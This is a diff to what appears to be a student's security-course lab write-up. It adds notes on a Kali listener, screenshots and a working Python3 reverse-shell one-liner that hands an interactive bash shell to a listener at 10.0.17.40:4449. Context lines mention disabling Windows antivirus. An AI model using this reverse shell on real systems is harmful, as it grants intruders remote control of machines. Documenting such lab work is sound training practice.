@@ -50,10 +50,21 @@ I turned off AV protection by navigating to Windows Security and turning off Rea
 
 <img width="713" height="265" alt="image" src="https://github.com/user-attachments/assets/059e9af6-f3bf-4e17-9da7-58a1b8e9ea5a" />
 
+Yup! Listening on Kali!
 
+<img width="1074" height="619" alt="image" src="https://github.com/user-attachments/assets/a170e7c6-0069-43d9-82bc-08e46f25a290" />
 
+## Creating a python3 reverse shell
+Lastly, I want to create a python3 reverse shell on one of the linux targets.
+
+python3 -c 'import socket,subprocess,os; s=socket.socket(socket.AF_INET,socket.SOCK_STREAM); v_ip="10.0.17.40";
+s.connect((v_ip,4449)); os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2); v_shell_path="/usr/bin/bash";v_shell_value="-i"; p=subprocess.call([v_shell_path,v_shell_value]);'
+
+<img width="1691" height="336" alt="image" src="https://github.com/user-attachments/assets/37dae558-b3dc-47da-8d78-dd64c0985f7f" />
+
+Yay! It works!
 
 **this concludes my work for this lab!**
 
 ### Reflection
-* 
+* I had some trouble connecting to the sec335-rocky VM via my credentials, but I found workarounds by working within pippin and bios instead!
